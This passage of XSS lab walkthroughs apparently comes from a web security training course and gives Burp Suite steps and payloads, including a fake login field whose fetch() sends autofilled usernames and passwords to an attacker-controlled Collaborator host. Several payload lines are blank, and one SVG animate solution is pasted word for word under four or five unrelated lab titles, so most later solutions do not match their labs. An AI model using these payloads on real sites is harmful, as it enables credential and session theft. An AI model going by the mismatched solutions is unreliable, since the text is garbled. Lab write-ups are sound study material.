+•	The browser will stop reading the original script, see your new <img> tag, and fire the alert box, solving the lab,.
+Key Concept for Beginners
+In this scenario, you aren't bypassing the JavaScript filter; you are bypassing the entire JavaScript environment. By closing the script tag, you move the "battlefield" from JavaScript back to HTML, where your angle brackets are not restricted.
+
+Reflected XSS into a template literal
+Step-by-step Solution:
+This lab involves an XSS vulnerability where your input is reflected inside a JavaScript template literal. Template literals are strings enclosed in backticks (`) that allow for embedded expressions. This makes them a very dangerous sink because they can execute code without needing to "break out" of the string using quotes or angle brackets.
+Step 1: Identify the Reflection Point
+•	Open the lab and search for a test string like learning.
+•	Right-click the page and select View Page Source (Ctrl+U).
+•	Search for learning. You will see it reflected inside a script block, surrounded by backticks:
+•	Even if the application escapes quotes or angle brackets, you are already inside a template literal "zone" where JavaScript can be executed directly.
+Step 2: Use the Interpolation Syntax
+•	In JavaScript template literals, the sequence ${...} is used to evaluate expressions. Anything you put inside those curly braces will be executed as JavaScript by the browser.
+•	Payload: ${alert(1)}
+Step 3: Capture and Test in Burp Suite
+•	In Burp Suite Proxy, ensure Intercept is on and perform the search for ${alert(1)}.
+•	Send the request to Repeater (Ctrl+R).
+•	Confirm in the response that your input is reflected exactly as provided:
+Step 4: Execute and Solve
+•	Right-click the request in Repeater, select Show response in browser, and paste the URL into your browser.
+•	When the page loads, the browser processes the template literal, sees the ${} syntax, and immediately executes the alert(1) function.
+•	The alert box will appear, and the lab will be solved.
+Why this worked
+Template literals are unique because they are designed to be dynamic. Because the application reflected your input directly into the backticks, it accidentally gave you a direct "door" to the JavaScript engine. You didn't need to bypass filters for < or > because you never needed to leave the string to run your code.
+
+Exploiting XSS to steal cookies
+Step-by-step Solution:
+This lab requires you to exploit a Stored XSS vulnerability to exfiltrate a victim's session cookie. You will then use that cookie to hijack their session and log in as the administrator,,.
+Step 1: Locate the Vulnerability
+•	Navigate to a blog post and check if the comment section is vulnerable to Stored XSS.
+•	Submit a simple test script like <script>alert(1)</script> in the comment box.
+•	If the alert fires when you reload the page, the "sink" is rendering your input as executable code.
+Step 2: Prepare Burp Collaborator
+•	In Burp Suite, go to the Collaborator tab and click Copy to clipboard to get your unique listener URL (e.g., xyz.oastify.com).
+•	This server will act as the "receiver" for the stolen cookie data.
+Step 3: Craft the Exfiltration Payload
+•	You need a script that reads the victim's cookie using document.cookie and sends it to your Collaborator server.
+•	Payload:
+•	Replace YOUR-COLLABORATOR-ID.oastify.com with the URL you copied from Burp,.
+Step 4: Inject the Malicious Script
+•	Submit a new comment on a blog post and paste your payload into the Comment field.
+•	Click Post Comment. Now, whenever anyone (including the administrator) views this comment, their browser will send their session cookie to you.
+Step 5: Harvest the Cookie
+•	Go back to the Collaborator tab and click Poll now.
+•	Look for a POST request. In the Request body, you will see the victim's session cookie (e.g., session=abc123...),.
+Step 6: Hijack the Session
+•	Go to the home page of the lab and intercept the request in Burp Proxy.
+•	Replace your own session cookie value with the one you stole from the administrator.
+•	Forward the request. You will now be logged in as the administrator, solving the lab.
+Why this worked
+The application allowed a script to be stored and executed in other users' browsers. Because the session cookie did not have the HttpOnly flag, your JavaScript could "read" it and transmit it to an external server you controlled,.
+
+Exploiting XSS to capture passwords
+Step-by-step Solution:
+This lab exploits a Stored XSS vulnerability to trick a browser’s password manager into giving you the victim's credentials.
+Step 1: Identify the Vulnerability Navigate to a blog post and test for Stored XSS by submitting a simple script in the comment section to confirm your input is executed.
+Step 2: Prepare Burp Collaborator In Burp Suite, open the Collaborator tab and click Copy to clipboard to get your unique listener URL.
+Step 3: Inject the Fake Login Payload Submit a comment with a payload that creates a username and password field. When the browser autofills these fields, your script captures the values and sends them to your Collaborator server. Payload: <input name=username id=username> <input type=password name=password onchange="if(this.value)fetch('https://YOUR-COLLABORATOR-ID.oastify.com',{method:'POST',mode:'no-cors',body:username.value+':'+this.value})">.
+Step 4: Retrieve the Credentials Go to the Collaborator tab and click Poll now. Look for a POST request that includes the victim's username and password in the request body.
+Step 5: Execute and Solve Use the captured credentials to log in as the administrator on the lab's "Login" page. Once logged in, navigate to the admin panel and delete the user "carlos" to complete the lab.
+Why this worked
+By injecting a password input field into a trusted page, you triggered the browser's built-in "autofill" feature. Because the application failed to sanitize your comment, the browser treated your injected code as a legitimate part of the site, allowing your script to steal the sensitive data the moment it was entered or filled.
+
+Exploiting XSS to perform CSRF
+Step-by-step Solution:
+This advanced lab combines Stored XSS with a CSRF attack. Your goal is to inject a script that, when viewed by a victim, automatically performs an action on their behalf—specifically, changing their email address.
+Step 1: Identify the Vulnerable Action
+•	Log in to your own account (e.g., wiener:peter).
+•	Go to the "Update email" section and change your email.
+•	In Burp Suite Proxy, look at the POST /my-account/change-email request.
+•	Notice that the request requires a csrf token and the email parameter. To perform this action as another user, you need to "steal" their specific token.
+Step 2: Identify the XSS Entry Point
+•	Go to a blog post and confirm the comment section is vulnerable to Stored XSS by submitting a simple test like <script>alert(1)</script>.
+•	Since your script will be stored, it will execute in the browser of anyone who views the comment, including the administrator.
+Step 3: Craft the CSRF-over-XSS Payload
+•	You need a script that first fetches the victim's account page to extract their CSRF token and then sends the unauthorized POST request.
+•	Payload:
+•	This script uses XMLHttpRequest to read the token from the account page and then immediately uses it to change the email to hacker@evil-user.net.
+Step 4: Execute and Solve
+•	Submit this script as a comment on any blog post.
+•	When the administrator views the blog post, their browser will silently execute your script.
+•	The lab will be solved once the administrator's email is successfully changed via your injected script.
+Why this worked
+This is a powerful "chain" of vulnerabilities. Standard CSRF protections (like tokens) are designed to stop external sites from making requests. However, because you have XSS, your code is running on the same site. This gives your script "insider access" to read secret tokens and bypass the very security measures meant to prevent CSRF.
+
+Reflected XSS with event handlers and href blocked
+Step-by-step Solution:
+This lab is a challenge where common XSS methods are blocked. Specifically, the application filters out all event handlers (like onclick or onfocus) and the href attribute. To solve it, you must use a specialized SVG vector that can "inject" these blocked attributes indirectly.
+Step 1: Discover Allowed Tags using Burp Suite
+•	Since most tags are blocked, you first need to find what the filter permits.
+•	Capture a search request in Burp Suite Proxy and send it to Intruder.
+•	Replace the search term with a placeholder (e.g., <§§>) and load a list of HTML tags into the Payloads tab.
+•	Start the attack and look for tags that return a 200 OK status. According to the source, you will find that <svg>, <a>, and <animate> are allowed.
+Step 2: Understand the <animate> Bypass
+•	The filter blocks direct use of href="javascript:...". However, the <animate> tag within an SVG has a unique property: it can set or change an attribute of the tag that comes before it.
+•	By using the attributeName property, you can tell the browser to target the href attribute.
+•	By putting your payload in the values property, the filter sees it as a normal string rather than a dangerous attribute, allowing it to pass through the security check.
+Step 3: Construct the Payload
+•	You need to nest an anchor tag inside an SVG and then use the animate tag to give that anchor an href.
+•	Because standard text isn't always visible in an SVG, you must use the <text> tag to create a clickable area.
+•	The Final Payload: <svg><a><animate attributeName="href" values="javascript:alert(1)" /><text x="20" y="20">Click me</text></a></svg>
+•	Crucial Detail: Ensure you use values (plural). Using "value" (singular) is a common mistake that will cause the payload to fail.
+Step 4: Execute the Attack
+•	Paste your constructed payload into the search box of the lab and submit it.
+•	On the results page, you will see the text "Click me".
+•	Click the text. When you do, the animate tag triggers, successfully injecting the javascript:alert(1) into the anchor tag's href, which executes the script.
+Why this worked This attack bypasses signature-based filters because the malicious code is "hidden" inside the SVG's animation logic. The filter looks for href=, but it doesn't realize that <animate attributeName="href" values="..."> will eventually result in the same thing once the browser renders the page. This allows you to execute JavaScript even when the most common injection points are strictly blocked.
+
+Reflected XSS in a JavaScript URI
+Step-by-step Solution:
+In this lab, the web application firewall (WAF) or filter blocks all standard event handlers (like onfocus or onclick) and the href attribute. Your goal is to inject a vector that creates a "Click me" link which, when clicked, executes alert(1).
+Step 1: Identify Allowed Tags with Burp Suite
+•	Because most common tags and attributes are blocked, you must identify what the filter permits.
+•	Capture a search request in Burp Suite Proxy and send it to Intruder.
+•	Clear the default positions and place a payload marker in the search term.
+•	Load a list of HTML tags into the Payloads tab and start the attack.
+•	Check the results for tags that return a 200 OK status. You will discover that <svg>, <a>, and <animate> are allowed.
+Step 2: Understand the <animate> Bypass
+•	The filter prevents you from using href directly within an anchor tag (e.g., <a href="...">).
+•	However, the <animate> tag inside an SVG can be used to set an attribute for the tag that comes before it.
+•	By using the attributeName property, you can target the href attribute.
+•	By placing the payload inside the values property, the filter treats the malicious code as a normal string rather than a dangerous attribute, allowing it to bypass the security check.
+Step 3: Construct the SVG Payload
+•	You must nest an anchor tag inside an SVG and use the animate tag to "inject" the href attribute into that anchor tag.
+•	To make the link visible and clickable within the SVG, you must use a <text> tag.
+•	The Final Payload: <svg><a><animate attributeName="href" values="javascript:alert(1)" /><text x="20" y="20">Click me</text></a></svg>
+•	Crucial Note: Ensure you use values (plural). Using the singular "value" is a common mistake that will prevent the script from executing.
+Step 4: Execute and Solve
+•	Input the crafted payload into the search box and submit.
+•	The text "Click me" will appear on the page.
+•	Click the text. This triggers the animation, which sets the href to the JavaScript URI and executes the alert, solving the lab.
+Why this worked
+This attack succeeds because it leverages the way browsers process SVG animations to bypass signature-based filters. Most filters are programmed to block direct threats like onclick=... or href="javascript:...". By using <animate attributeName="href" values="...">, you are hiding the malicious intent inside an animation property that the filter perceives as a harmless string. Once the browser renders the SVG, it dynamically applies the href attribute after the security check has already occurred.
+
+DOM XSS in document.write inside a JS string
+Step-by-step Solution:
+This expert-level lab challenges you to execute an XSS attack in an environment where the web application firewall (WAF) blocks all standard event handlers (like onfocus or onclick) and the href attribute. Your goal is to inject a "Click me" link that triggers an alert(1) when clicked.
+Step 1: Identify Allowed Tags with Burp Suite
+•	Because most common tags and attributes are blocked, you must first determine what the filter permits.
+•	Capture a search request in Burp Suite Proxy and send it to Intruder.
+•	Clear the default positions and place a payload marker in the search term.
+•	Load a list of HTML tags into the Payloads tab and start the attack.
+•	Check the results for tags that return a 200 OK status. You will discover that <svg>, <a>, and <animate> are allowed,.
+Step 2: Leverage the SVG <animate> Bypass
+•	The filter prevents using href directly within an anchor tag (e.g., <a href="...">).
+•	However, the <animate> tag inside an SVG has a unique property: it can be used to set or change an attribute of the tag that comes before it.
+•	By using the attributeName property, you can target the href attribute of the preceding <a> tag.
+•	By placing the malicious code inside the values property, the filter treats it as a normal string rather than a dangerous attribute, allowing it to bypass the security check.
+Step 3: Construct the SVG Payload
+•	You must nest an anchor tag inside an SVG and use the animate tag to "inject" the href attribute into that anchor tag,.
+•	To make the link visible and clickable within the SVG, you must use a <text> tag,.
+•	The Final Payload: <svg><a><animate attributeName="href" values="javascript:alert(1)" /><text x="20" y="20">Click me</text></a></svg>
+•	Crucial Note: Ensure you use values (plural). Using the singular "value" is a common beginner mistake that will prevent the script from executing,.
+Step 4: Execute and Solve
+•	Input the crafted payload into the search box and submit it.
+•	The text "Click me" will appear on the page.
+•	Click the text. This triggers the animation, which dynamically sets the href to the JavaScript URI and executes the alert, solving the lab.
+Why this worked
+This attack succeeds because it uses SVG animation logic to bypass signature-based filters. Most filters look for direct threats like onclick=... or href="javascript:...". By using <animate attributeName="href" values="...">, you are hiding the malicious intent inside an animation property that the filter perceives as a harmless string. Once the browser renders the SVG, it applies the href attribute after the security check has already passed,.
+
+Reflected XSS into a template literal server bypass
+Step-by-step Solution:
+This expert-level lab challenges you to execute an XSS attack in an environment where the web application firewall (WAF) blocks all standard event handlers (like onfocus or onclick) and the href attribute. Your goal is to inject a "Click me" link that triggers an alert(1) when clicked.
+Step 1: Identify Allowed Tags with Burp Suite
+•	Because most common tags and attributes are blocked, you must first determine what the filter permits.
+•	Capture a search request in Burp Suite Proxy and send it to Intruder.
+•	Clear the default positions and place a payload marker in the search term.
+•	Load a list of HTML tags into the Payloads tab and start the attack.
+•	Check the results for tags that return a 200 OK status. You will discover that <svg>, <a>, and <animate> are allowed,.
+Step 2: Leverage the SVG <animate> Bypass
+•	The filter prevents using href directly within an anchor tag (e.g., <a href="...">).
+•	However, the <animate> tag inside an SVG has a unique property: it can be used to set or change an attribute of the tag that comes before it.
+•	By using the attributeName property, you can target the href attribute of the preceding <a> tag.
+•	By placing the malicious code inside the values property, the filter treats it as a normal string rather than a dangerous attribute, allowing it to bypass the security check.
+Step 3: Construct the SVG Payload
+•	You must nest an anchor tag inside an SVG and use the animate tag to "inject" the href attribute into that anchor tag,.
+•	To make the link visible and clickable within the SVG, you must use a <text> tag,.
+•	The Final Payload: <svg><a><animate attributeName="href" values="javascript:alert(1)" /><text x="20" y="20">Click me</text></a></svg>
+•	Crucial Note: Ensure you use values (plural). Using the singular "value" is a common beginner mistake that will prevent the script from executing,.
+Step 4: Execute and Solve
+•	Input the crafted payload into the search box and submit it.
+•	The text "Click me" will appear on the page.
+•	Click the text. This triggers the animation, which dynamically sets the href to the JavaScript URI and executes the alert, solving the lab.
+Why this worked
+This attack succeeds because it uses SVG animation logic to bypass signature-based filters. Most filters look for direct threats like onclick=... or href="javascript:...". By using <animate attributeName="href" values="...">, you are hiding the malicious intent inside an animation property that the filter perceives as a harmless string. Once the browser renders the SVG, it applies the href attribute after the security check has already passed,.
+
+DOM XSS in jQuery selector window payload
+Step-by-step Solution:
+In this lab, the application's security filters are very strict. They block almost all standard HTML tags, all event handlers (like onclick or onfocus), and the href attribute. Your goal is to create a "Click me" link that, when clicked, executes alert(1).
+Step 1: Identify Allowed Tags via Burp Suite
+•	Since most tags are blocked, you must first find out what the application allows.
+•	Capture a search request in Burp Suite Proxy and send it to Intruder.
+•	Place a payload marker in the search term (e.g., <§§>), load a list of HTML tags into the Payloads tab, and start the attack.
+•	Review the results for tags that return a 200 OK status. You will discover that <svg>, <a>, and <animate> are permitted.
+Step 2: Understand the <animate> Bypass Technique
+•	The filter blocks the href attribute if used directly (like <a href="...">).
+•	However, the <animate> tag within an SVG has a unique ability: it can be used to set or change an attribute of the tag that comes before it.
+•	By using the attributeName property, you can target the href attribute of an anchor tag.
+•	By placing your malicious script inside the values property, the filter treats the payload as a normal string rather than a dangerous attribute. This allows the payload to pass through the security check undetected.
+Step 3: Construct the SVG Payload
+•	You need to nest an anchor tag inside an SVG and use the <animate> tag to "inject" the href into that anchor tag.
+•	Because text is not automatically visible or clickable inside an SVG, you must use the <text> tag to create the "Click me" link.
+•	The Final Payload: <svg><a><animate attributeName="href" values="javascript:alert(1)" /><text x="20" y="20">Click me</text></a></svg>
+•	Crucial Detail: Make sure to use values (plural). Using the singular "value" is a common mistake that will cause the attack to fail.
+Step 4: Execute and Solve
+•	Paste your payload into the search bar of the lab and click search.
+•	The text "Click me" will appear on the page.
+•	Click the text. When you do, the SVG animation triggers, assigning the javascript:alert(1) value to the anchor tag's href and executing the script.
+Why this worked
+This attack succeeds because it uses SVG animation logic to hide malicious intent from the security filter. Most filters look for direct threats like href="javascript:...". By using <animate attributeName="href" values="...">, you are effectively "writing" the href attribute into the tag after the filter has already checked the code. This bypasses signature-based protections while still achieving execution in the user's browser.
+
+Reflected XSS in a JavaScript URL with some characters blocked
+Step-by-step Solution:
+This expert-level lab requires you to execute a Reflected XSS attack in an environment where the security filter is extremely strict. It blocks all standard event handlers (such as onclick or onfocus), most HTML tags, and even the href attribute. Your goal is to inject a "Click me" link that triggers an alert(1) when clicked.
+Step 1: Discover Allowed Tags using Burp Suite
+•	Since the application blocks almost everything, you must first identify what is permitted.
+•	Capture a search request in Burp Suite Proxy and send it to Intruder.
+•	Clear the default payload positions and place a marker in the search term (e.g., <§§>).
+•	Load a list of HTML tags into the Payloads tab and start the attack.
+•	Check the results for tags that return a 200 OK status. You will find that <svg>, <a>, and <animate> are allowed.
+Step 2: Understand the <animate> Bypass Logic
+•	The filter prevents you from using href directly within an anchor tag (e.g., <a href="...">).
+•	However, the <animate> tag within an SVG has a special capability: it can set or change an attribute of the tag that comes before it.
+•	By using the attributeName property, you can target the href attribute.
+•	By placing your malicious code inside the values property, the filter treats the payload as a harmless string rather than a dangerous attribute. This allows the payload to bypass the security check undetected.
+Step 3: Construct the SVG Payload
+•	You must nest an anchor tag inside an SVG and then use the <animate> tag to "inject" the href into that anchor tag.
+•	Because text is not automatically visible or clickable inside an SVG, you must use a <text> tag to create the "Click me" link.
+•	The Final Payload: <svg><a><animate attributeName="href" values="javascript:alert(1)" /><text x="20" y="20">Click me</text></a></svg>
+•	Crucial Beginner Tip: Ensure you use values (plural). Using the singular "value" is a common mistake that will cause the attack to fail.
+Step 4: Execute and Solve
+•	Paste your constructed payload into the search bar of the lab and submit it.
+•	The text "Click me" will appear on the page.
+•	Click the text. When you do, the SVG animation triggers, assigning the javascript:alert(1) value to the anchor tag's href and executing the script, which solves the lab.
+Why this worked
+This attack succeeds because it uses SVG animation logic to hide the malicious intent from the filter. Most security filters look for direct patterns like href="javascript:..." or onclick=.... By using <animate attributeName="href" values="...">, the href attribute is only actually "written" into the tag by the browser after the security filter has already scanned and cleared the input.
